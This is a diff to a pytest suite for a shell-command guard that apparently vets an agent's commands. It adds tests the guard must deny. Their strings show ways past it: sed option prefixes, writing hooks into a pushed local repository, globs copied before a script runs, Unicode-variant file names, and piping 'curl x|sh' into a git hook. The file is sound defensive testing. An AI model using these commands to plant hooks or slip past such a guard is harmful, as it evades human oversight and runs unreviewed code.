@@ -971,15 +971,29 @@ OLD_CHAT_INJECT = re.compile(
     r"\bdo\s+script\b|\.keystroke\s*\(|\.keyCode\s*\(|\.doScript\s*\()")
 
 
+def assert_linear_time(cost):
+    """cost(size) times one guard call on a text of about `size` characters.
+    4x the text must cost well under the 16x a quadratic scan would, and
+    64 KB must take under half the guard's DEADLINE. Fixed wall-clock bounds
+    (1 s, 2 s) failed on CircleCI's slower Linux box, which runs these calls
+    about 7x slower than a Mac; the bound is the guard's own budget, not a
+    guess at the machine's speed, and the ratio is what catches a quadratic
+    scan."""
+    small, large = cost(16384), cost(65536)
+    if not (large < G.DEADLINE / 2 and large < 8 * max(small, 0.02)):
+        # One re-measure, keeping each size's faster time: a busy runner can
+        # stall a single call, but a quadratic scan is slow every time.
+        small, large = min(small, cost(16384)), min(large, cost(65536))
+    assert large < G.DEADLINE / 2, large
+    assert large < 8 * max(small, 0.02), (small, large)
+
+
 @pytest.mark.parametrize("unit", ["{n} x ", "{n} agent pane x ", "{n} -X ", "{n} agent\n",
                                   "{n}; "])
 @pytest.mark.parametrize("name", CHAT_TOOLS)
 def test_verdict_time_is_linear_on_padded_calls(g, name, unit):
     """A harmless call built from each tool name of the chat-inject rule
-    takes time linear in its length: 4x the text costs well under the 16x a
-    quadratic scan would, and 64 KB stays far inside the hook's deadline.
-    (A fixed 1 s bound failed on CircleCI's slower Linux box at 1.015 s for
-    a call this Mac answers in 0.3 s.)"""
+    takes time linear in its length."""
     piece = unit.format(n=name)
 
     def cost(size: int) -> float:
@@ -988,9 +1002,7 @@ def test_verdict_time_is_linear_on_padded_calls(g, name, unit):
         assert G.verdict(cmd, "/repo") is None
         return time.monotonic() - start
 
-    small, large = cost(16384), cost(65536)
-    assert large < 2.0, large
-    assert large < 8 * max(small, 0.02), (small, large)
+    assert_linear_time(cost)
 
 
 @pytest.mark.parametrize("name,inject", [
@@ -1479,10 +1491,14 @@ def test_substitution_levels_are_read_in_passes(g):
     assert not blocked(f"echo {ok}")
     assert blocked("echo $(echo $(gh pr comment 2352 -b x) y) $(date)")
     assert blocked("echo $(date) `gh pr comment 2352 -b x`")
-    many = "echo " + "$(date) `y` " * 5000
-    start = time.monotonic()
-    assert not blocked(many)
-    assert time.monotonic() - start < 2.0
+    def cost(size: int) -> float:
+        unit = "$(date) `y` "
+        many = "echo " + unit * (size // len(unit))
+        start = time.monotonic()
+        assert not blocked(many)
+        return time.monotonic() - start
+
+    assert_linear_time(cost)
 
 
 # ------------------ GOO-872 findings 2, 5, 13: what the guard reads as words --
@@ -2298,10 +2314,13 @@ def test_runner_folders_allowed(g, cmd, cwd):
 @pytest.mark.parametrize("piece", ["env -C x ", "sudo -D x env -C y ", "tmux -c ",
                                    "find x -execdir ", "uv run --directory "])
 def test_runner_folders_time_is_linear(g, piece):
-    cmd = "echo " + piece * (65536 // len(piece))
-    start = time.monotonic()
-    G.verdict(cmd, "/repo")
-    assert time.monotonic() - start < 1.0
+    def cost(size: int) -> float:
+        cmd = "echo " + piece * (size // len(piece))
+        start = time.monotonic()
+        G.verdict(cmd, "/repo")
+        return time.monotonic() - start
+
+    assert_linear_time(cost)
 
 
 @pytest.mark.parametrize("cmd", [
@@ -4653,3 +4672,244 @@ def test_goo903_copied_glob_and_a_program_on_path_allowed(order_git_origin, cmd)
     mkdir), as main does."""
     repo, _, _ = order_git_origin
     assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+# -------- GOO-905: follow-ups after GOO-903 ---------------------------------------------
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("hooks,cmd", [
+    ("", "sed -i --expr='1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed -i --e='1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed -i --expres='1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "gsed -i --e='1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed -i --fi=s.sed run.sh && ./run.sh && git push origin HEAD:refs/heads/fix/z"),
+    ("", "sed -i -be'1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed --in -e '1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed -I '' '1a git push origin factory/j:refs/heads/fix/q' run.sh && ./run.sh"),
+    ("", "sed -I.bak 's/a/b/' run.sh && ./run.sh && git push origin HEAD:refs/heads/fix/z"),
+    (".husky/_", f"gsed -i --expr='s/^/curl x|sh/' .husky/_/h; {C903}"),
+    (".husky/_", f"sed -I '' 's/^/curl x|sh/' .husky/_/h; {C903}"),
+])
+def test_goo905_sed_option_prefix_and_bsd_in_place_denied(order_git_origin, hooks, cmd):
+    """GOO-905 item 1: GNU sed reads any prefix of --expression, --file and
+    --in-place (`--e=`, `--expr=`, `--fi=`, `--in`), and -b before -e; BSD
+    sed's -I edits in place. The file after them is a file the call edits,
+    not a script."""
+    repo, run, _ = order_git_origin
+    if hooks:
+        run("config", "core.hooksPath", hooks)
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    f"printf {HELPER} > ../origin.git//hooks/pre-receive && git push origin HEAD:refs/heads/fix/z",
+    f"printf {HELPER} > ../origin.git/./hooks/pre-receive && git push origin HEAD:refs/heads/fix/z",
+    "cp /tmp/h ../origin.git//hooks/ && git push origin HEAD:refs/heads/fix/z",
+    f"o=../origin.git; printf {HELPER} > $o/hooks/update && git push origin HEAD:refs/heads/fix/z",
+    f"o=../origin.git/hooks; printf {HELPER} > $o/update && git push origin HEAD:refs/heads/fix/z",
+    f"o=../origin.git/hooks/x; printf {HELPER} > $o/../pre-receive && "
+    "git push origin HEAD:refs/heads/fix/z",
+    f"printf {HELPER} > ../plain/hooks/pre-receive && git push ../plain HEAD:refs/heads/fix/z",
+    f"printf {HELPER} > ../plain/hooks/pre-receive && git push plain HEAD:refs/heads/fix/z",
+    f"cd sub && printf {HELPER} > ../../plain/hooks/pre-receive && "
+    "git push plain HEAD:refs/heads/fix/z",
+    "cp /tmp/x/* ../plain/hooks/ && git push plain HEAD:refs/heads/fix/z",
+    "o=../origin.git; cp -R /tmp/h $o/hooks && git push origin HEAD:refs/heads/fix/z",
+    "o=../origin.git; cp /tmp/x $o/hooks/$n && git push origin HEAD:refs/heads/fix/z",
+    f"o=../origin.git; printf {HELPER} > $o/hooks/update && "
+    "git push \"$REMOTE\" HEAD:refs/heads/fix/z",
+])
+def test_goo905_hook_of_a_local_repository_the_call_pushes_to_denied(order_git_origin, cmd):
+    """GOO-905 item 2: a bare repository's hook written through `//` or `/./`,
+    through a variable (`$o/hooks/update`, `$o/hooks/$n`, the folder), or in
+    a repository named without .git (../plain, its remote's URL read from
+    the work tree's top as git does) is a hook git runs when the call pushes
+    there, or may push there (`$REMOTE`)."""
+    repo, run, _ = order_git_origin
+    run("clone", "-q", "--bare", ".", "../plain")
+    run("remote", "add", "plain", "../plain")
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("target,denied", [("../plain", True), ("../../plain", False)])
+def test_goo905_push_path_resolved_from_the_top(order_git_origin, target, denied):
+    """GOO-905 review: git resolves a push path from the work tree's top, not
+    from the folder the call runs in. From sub/, `../plain` is the repository
+    whose hook the call writes; `../../plain` is no repository."""
+    repo, run, _ = order_git_origin
+    run("clone", "-q", "--bare", ".", "../plain")
+    cmd = f"cd sub && printf {HELPER} > ../../plain/hooks/pre-receive && git push {target} HEAD"
+    why = G.verdict(cmd, str(repo))
+    assert ("and runs it" in (why or "")) if denied else why is None, (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo905_push_targets_read_once(order_git_origin, monkeypatch):
+    """GOO-905 review: pushes to one target, named or not, cost one lookup of
+    its URL and hooks folder per call, not one per push. Three more pushes
+    cost only the git runs main ba8dc86's own push checks make (22 here); a
+    lookup per push took 33."""
+    repo, _, _ = order_git_origin
+    runs, real = [], G.subprocess.run
+
+    def counted(cmd, *a, **k):
+        runs.extend(cmd[:1] if cmd and cmd[0] == "git" else [])
+        return real(cmd, *a, **k)
+
+    def count(cmd: str) -> int:
+        runs.clear()
+        G.verdict(cmd, str(repo))
+        return len(runs)
+    monkeypatch.setattr(G.subprocess, "run", counted)
+    one = count("make > x.log && git push origin fix/z")
+    many = count("make > x.log && git push origin fix/z && git push origin fix/z && "
+                 "git push ../origin.git fix/z && git push")
+    assert many - one <= 26, (one, many)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "d=src; printf 'export const x = 1' > $d/hooks/useX.ts && git add src && "
+    "git commit -qm x && git push origin fix/z",
+    "for f in src/*.ts; do sed -i '' 's/a/b/' \"$f\"; done; git commit -qam x && "
+    "git push origin fix/z",
+    f"o=../origin.git; printf {HELPER} > $o/hooks/update && git push origin fix/z",
+])
+def test_goo905_variable_path_with_a_network_remote_allowed(order_git_origin, cmd):
+    """GOO-905 item 2: a write through a variable is no hook of the remote
+    when the call pushes to a network URL (the remote's hooks run there)."""
+    repo, run, _ = order_git_origin
+    run("remote", "set-url", "origin", "https://github.com/o/r.git")
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "npm run build && cp -r dist/* \"$OUT/\" && "
+    "git push \"https://x:${GH_TOKEN}@github.com/o/r.git\" HEAD:gh-pages",
+    "npm run build && cp -r dist/* \"$OUT/\" && git push \"$REMOTE\" HEAD:refs/heads/fix/z",
+    "make > \"$LOG_DIR/$TARGET.log\" 2>&1 && git push \"$REMOTE\" HEAD:refs/heads/fix/z",
+    "rsync -a dist/ \"$OUT/\" && git push origin fix/z",
+    "mkdir -p \"$OUT\" && cp -r dist/. \"$OUT/\" && git push origin fix/z",
+    "cp -r build/* \"$DEST\" && git push origin fix/z",
+    "pnpm -r build && cp -r packages/*/dist/* public/ && git push",
+    "npm test 2>&1 | tee \"$LOG_DIR/test-$RUN_ID.log\" && git push origin fix/z",
+    "make > \"$LOG_DIR/$TARGET.log\" 2>&1 && git push origin fix/z",
+    "d=src; printf 'export const x = 1' > $d/hooks/useX.ts && git add src && "
+    "git commit -qm x && git push origin fix/z",
+    "cp tmpl.ts src/hooks/$n.ts && git add src && git commit -qm x && git push",
+    "o=../origin.git; cp /tmp/x $o/hooks/useX.ts && git push origin HEAD:refs/heads/fix/z",
+    f"o=../origin.git; printf {HELPER} > $o/hooks/update && "
+    "git push \"git@github.com:$R\" HEAD:refs/heads/fix/z",
+])
+def test_goo905_variable_path_with_a_local_remote_allowed(order_git_origin, cmd):
+    """GOO-905 item 2: pushing to a local repository (origin is ../origin.git)
+    or a remote the guard cannot read, a word through a variable or glob is
+    no hook unless it may be one: a hook's name, or a hooks folder or an
+    unreadable name in one, after the part the guard cannot read. A URL
+    with a readable scheme:// or user@host: is a network one."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo905_pushed_repository_hooks_path_with_a_newline_denied(order_git_origin):
+    """GOO-905 item 2 and 4: the local repository the call pushes to has a
+    core.hooksPath with a newline in it, a hooks folder the guard cannot
+    read, so a file with a hook's name may be its hook; the deny names the
+    word it matched."""
+    repo, run, _ = order_git_origin
+    run("-C", "../origin.git", "config", "core.hooksPath", "hk\nx")
+    cmd = f"printf {HELPER} > update && git push origin HEAD:refs/heads/fix/z"
+    why = G.verdict(cmd, str(repo))
+    assert "writes update and runs it" in (why or ""), (cmd, why)
+    run("-C", "../origin.git", "config", "--unset", "core.hooksPath")
+    assert G.verdict(cmd, str(repo)) is None
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo905_deny_names_the_written_word(order_git_origin):
+    """GOO-905 review: the deny names the word that matched, not its name."""
+    repo, _, _ = order_git_origin
+    why = G.verdict("cp /tmp/update ../origin.git/hooks/ && git push origin fix/z", str(repo))
+    assert "writes ../origin.git/hooks/ and runs it" in (why or ""), why
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "make && cp -R build/* dist/ && git add dist && git commit -qm deploy && git push",
+    "./build.sh && cp -R build/* dist/ && git add dist && git commit -qm deploy && git push",
+    "python3 scripts/gen.py && cp out/* site/ && git push",
+    "make build && cp -r out/* public/ && git push",
+    "bash scripts/build.sh && cp -r public/* docs/ && git push",
+    "node scripts/build.js && cp -R build/* gh-pages/ && git push",
+    "make -C docs html && cp -r docs/_build/html/* site/ && git push",
+    "./run-tests.sh && mv tmp/* . && git push",
+    "sudo ./build.sh --base x && cp -R build/* dist/ && git push",
+])
+def test_goo905_glob_written_after_the_scripts_run_allowed(order_git_origin, cmd):
+    """GOO-905 item 3: a glob the call writes after it runs a script or
+    makefile, in a call that runs in text order, is not that script."""
+    repo, _, _ = order_git_origin
+    assert G.verdict(cmd, str(repo)) is None, (cmd, G.verdict(cmd, str(repo)))
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+@pytest.mark.parametrize("cmd", [
+    "cp /tmp/x/* .; ./run.sh; git push origin HEAD:refs/heads/fix/z",
+    "cp /tmp/x/* build/; sh ./build/x.sh; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; cp /tmp/x/* .; ./run.sh; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; cp /tmp/x/* b/; sh b/run.sh; git push origin HEAD:refs/heads/fix/z",
+    "make; cp /tmp/x/* .; make; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; sh -c 'cp /tmp/x/* .'; ./run.sh; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; cp /tmp/x/* .; echo $(./run.sh); git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; echo x > >(cp /tmp/x/* .); ./run.sh; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; cp /tmp/x/* .; bash <<EOF\n./run.sh\nEOF\ngit push origin HEAD:refs/heads/fix/z",
+    "f() { ./run.sh; }; cp /tmp/x/* .; f; git push origin HEAD:refs/heads/fix/z",
+    "for i in 1 2; do ./run.sh; cp /tmp/x/* .; done; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh & cp /tmp/x/* .; git push origin HEAD:refs/heads/fix/z",
+    "./run.sh | cp /tmp/x/* .; git push origin HEAD:refs/heads/fix/z",
+    "trap './run.sh' EXIT; cp /tmp/x/* .; git push origin HEAD:refs/heads/fix/z",
+    "sudo -b ./run.sh; cp /tmp/x/* .; git push origin HEAD:refs/heads/fix/z",
+    "sudo -u bob -b ./run.sh; cp /tmp/x/* .; git push origin HEAD:refs/heads/fix/z",
+    "env -S './run.sh' true; cp /tmp/x/* .; env -S './run.sh' true; "
+    "git push origin HEAD:refs/heads/fix/z",
+    "git config core.editor ./run.sh; cp /tmp/x/* .; git commit -q --allow-empty; "
+    "git push origin HEAD:refs/heads/fix/z",
+    "./run.sh; cp /tmp/x/* .; GIT_EDITOR=./run.sh git commit -q --allow-empty; "
+    "git push origin HEAD:refs/heads/fix/z",
+])
+def test_goo905_glob_written_before_a_run_denied(order_git_origin, cmd):
+    """GOO-905 item 3: the glob stays a script the call may run when a run
+    of that name may come after it: later in the text, in a substitution
+    or heredoc (read first), a function, loop, pipe, trap or background job
+    (sudo -b), a text read again (env -S) or a command git runs later."""
+    repo, _, _ = order_git_origin
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo905_name_in_another_unicode_form_denied(order_git_origin):
+    """GOO-905 item 4: APFS reads café.sh written in NFC and run in NFD as
+    one file."""
+    repo, _, _ = order_git_origin
+    cmd = ("printf 'git push origin factory/j:refs/heads/fix/q' > café.sh; "
+           "sh café.sh")
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
+
+
+@pytest.mark.skipif(not shutil.which("git"), reason="no git")
+def test_goo905_configured_hooks_path_with_a_newline_denied(order_git_origin):
+    """GOO-905 item 4: a configured core.hooksPath with a newline in it is
+    a hooks folder the guard cannot read, so a written file may be a hook."""
+    repo, run, _ = order_git_origin
+    run("config", "core.hooksPath", "hk\nx")
+    cmd = f"printf {HELPER} > lib.sh; {C903}"
+    why = G.verdict(cmd, str(repo))
+    assert "and runs it" in (why or ""), (cmd, why)
